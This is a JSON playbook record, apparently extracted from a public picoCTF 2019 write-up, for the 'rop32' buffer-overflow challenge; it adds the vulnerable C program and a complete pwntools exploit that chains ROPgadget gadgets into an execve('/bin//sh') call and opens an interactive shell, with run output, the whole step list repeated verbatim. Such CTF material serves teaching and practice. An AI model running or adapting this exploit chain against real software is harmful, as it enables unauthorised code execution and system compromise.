@@ -1,0 +1,164 @@
+{
+  "id": "dvd848-ctfs-a4d2c6bfe649",
+  "technique_id": "TECH-848CA44A59BB0B60",
+  "name": "rop32",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "https",
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Can you exploit the following program to get a flag?",
+  "concept": "Can you exploit the following program to get a flag?",
+  "objective": "Reproduce the documented solution for rop32 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/rop32.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2019_picoCTF/rop32.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:54:53.011054+00:00",
+    "content_sha256": "11fef14265e40056d5dbad331a2061c8df8d82cc093c2dbb11327a74e1d4f579",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "ed7a2322a82683e53db21a979cb2d5ff462b1a2ae420ca426433a52ce9fc47a9",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/rop32.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/rop32.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:54:53.011097+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "rop32",
+      "buffer_overflow",
+      "picoCTF"
+    ],
+    "services": [
+      "https",
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you exploit the following program to get a flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nvoid vuln() {\n  char buf[16];\n  printf(\"Can you ROP your way out of this one?\\n\");\n  return gets(buf);\n\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n\n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's can-you-gets-me. We use the same strategy as last year, utilizing ROPGadget to create the ROP gadget for us. Note that we had to supply a --badbytes 0a to ROPGadget in order to receive an exploit that doesn't contain a line feed (a.k.a. newline, \\n, or 0xa in ASCII). Otherwise, gets() will remove anything after it and the ROP chain will fail: The C library function char *gets(char *str) reads a line from stdin and stores it into the string pointed to by s",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/rop32_2_8cd220e3284b3f110fe852cc6ec9e564/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    Canary found\n# NX:       NX enabled\n# PIE:      No PIE (0x8048000)\n\nimport os\nfrom struct import pack\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Can you ROP your way out of this one?\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(50, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {} ({}-byte architecture)\".format(offset, exe.bytes))\n    return offset\n\ndef get_rop(overflow_offset):\n    # execve generated by ROPgadget\n    # ROPgadget --binary ./vuln  --ropchain --badbytes 0a\n\n    p = ''\n\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da060) # @ .data\n    p += pack('<I', 0x08056334) # pop eax ; pop edx ; pop ebx ; ret\n    p += '/bin'\n    p += pack('<I', 0x080da060) # padding without overwrite edx\n    p += pack('<I', 0x41414141) # padding\n    p += pack('<I', 0x08056e65) # mov dword ptr [edx], eax ; ret\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da064) # @ .data + 4\n    p += pack('<I', 0x08056334) # pop eax ; pop edx ; pop ebx ; ret\n    p += '//sh'\n    p += pack('<I', 0x080da064) # padding without overwrite edx\n    p += pack('<I', 0x41414141) # padding\n    p += pack('<I', 0x08056e65) # mov dword ptr [edx], eax ; ret\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da068) # @ .data + 8\n    p += pack('<I', 0x08056420) # xor eax, eax ; ret\n    p += pack('<I', 0x08056e65) # mov dword ptr [edx], eax ; ret\n    p += pack('<I', 0x080481c9) # pop ebx ; ret\n    p += pack('<I', 0x080da060) # @ .data\n    p += pack('<I', 0x0806ee92) # pop ecx ; pop ebx ; ret\n    p += pack('<I', 0x080da068) # @ .data + 8\n    p += pack('<I', 0x080da060) # padding without overwrite ebx\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da068) # @ .data + 8\n    p += pack('<I', 0x08056420) # xor eax, eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x08049563) # int 0x80\n\n    return fit({overflow_offset: p})\n\noverflow_offset = get_overflow_offset()\n\nio = start()\npayload = get_rop(overflow_offset)\n\nlog.info(\"Sending payload: \\n{}\".format(hexdump(payload)))\n\nsend_payload(io, payload)\n\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/rop32# python exploit.py\n[*] '/media/sf_CTFs/pico/rop32/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.uDn639usty'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/rop32_2_8cd220e3284b3f110fe852cc6ec9e564'\n[+] Starting local process '/media/sf_CTFs/pico/rop32/vuln': pid 1244\n[*] Process '/media/sf_CTFs/pico/rop32/vuln' stopped with exit code -11 (SIGSEGV) (pid 1244)\n[+] Parsing cor",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Can you exploit the following program to get a flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 16\n\nvoid vuln() {\n  char buf[16];\n  printf(\"Can you ROP your way out of this one?\\n\");\n  return gets(buf);\n\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n\n  // Set the gid to the effective gid\n  // this prevents /bin/sh from dropping the privileges\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  vuln();\n  \n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's can-you-gets-me. We use the same strategy as last year, utilizing ROPGadget to create the ROP gadget for us. Note that we had to supply a --badbytes 0a to ROPGadget in order to receive an exploit that doesn't contain a line feed (a.k.a. newline, \\n, or 0xa in ASCII). Otherwise, gets() will remove anything after it and the ROP chain will fail: The C library function char *gets(char *str) reads a line from stdin and stores it into the string pointed to by s",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/rop32_2_8cd220e3284b3f110fe852cc6ec9e564/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    Canary found\n# NX:       NX enabled\n# PIE:      No PIE (0x8048000)\n\nimport os\nfrom struct import pack\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Can you ROP your way out of this one?\", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(50, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {} ({}-byte architecture)\".format(offset, exe.bytes))\n    return offset\n\ndef get_rop(overflow_offset):\n    # execve generated by ROPgadget\n    # ROPgadget --binary ./vuln  --ropchain --badbytes 0a\n\n    p = ''\n\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da060) # @ .data\n    p += pack('<I', 0x08056334) # pop eax ; pop edx ; pop ebx ; ret\n    p += '/bin'\n    p += pack('<I', 0x080da060) # padding without overwrite edx\n    p += pack('<I', 0x41414141) # padding\n    p += pack('<I', 0x08056e65) # mov dword ptr [edx], eax ; ret\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da064) # @ .data + 4\n    p += pack('<I', 0x08056334) # pop eax ; pop edx ; pop ebx ; ret\n    p += '//sh'\n    p += pack('<I', 0x080da064) # padding without overwrite edx\n    p += pack('<I', 0x41414141) # padding\n    p += pack('<I', 0x08056e65) # mov dword ptr [edx], eax ; ret\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da068) # @ .data + 8\n    p += pack('<I', 0x08056420) # xor eax, eax ; ret\n    p += pack('<I', 0x08056e65) # mov dword ptr [edx], eax ; ret\n    p += pack('<I', 0x080481c9) # pop ebx ; ret\n    p += pack('<I', 0x080da060) # @ .data\n    p += pack('<I', 0x0806ee92) # pop ecx ; pop ebx ; ret\n    p += pack('<I', 0x080da068) # @ .data + 8\n    p += pack('<I', 0x080da060) # padding without overwrite ebx\n    p += pack('<I', 0x0806ee6b) # pop edx ; ret\n    p += pack('<I', 0x080da068) # @ .data + 8\n    p += pack('<I', 0x08056420) # xor eax, eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x0807c2fa) # inc eax ; ret\n    p += pack('<I', 0x08049563) # int 0x80\n\n    return fit({overflow_offset: p})\n\noverflow_offset = get_overflow_offset()\n\nio = start()\npayload = get_rop(overflow_offset)\n\nlog.info(\"Sending payload: \\n{}\".format(hexdump(payload)))\n\nsend_payload(io, payload)\n\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/rop32# python exploit.py\n[*] '/media/sf_CTFs/pico/rop32/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    Canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.uDn639usty'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/rop32_2_8cd220e3284b3f110fe852cc6ec9e564'\n[+] Starting local process '/media/sf_CTFs/pico/rop32/vuln': pid 1244\n[*] Process '/media/sf_CTFs/pico/rop32/vuln' stopped with exit code -11 (SIGSEGV) (pid 1244)\n[+] Parsing cor",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:54:53.377752+00:00",
+  "updated_at": "2026-11-26T14:20:16.320648+00:00"
+}
